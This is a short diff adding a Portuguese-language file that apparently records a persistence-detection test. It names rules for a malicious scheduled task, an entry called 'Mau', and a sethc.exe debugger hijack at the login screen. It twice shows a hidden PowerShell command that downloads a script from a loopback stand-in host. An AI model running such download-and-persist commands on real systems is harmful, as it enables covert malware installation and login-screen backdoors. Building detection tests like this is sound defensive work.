@@ -1,0 +1,12 @@
+TarefaMa: Regra 44: \Pasta\TarefaMa, baixa um programa da internet
+Mau: Regra 43: Mau, baixa um programa da internet
+Debugger: Regra 46: sethc.exe da tela de login
+
+
+Mau : powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1"
+
+
+
+tarefa: True
+depois de 2 min: Mau powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1"
+avisos 43/44/46: 8
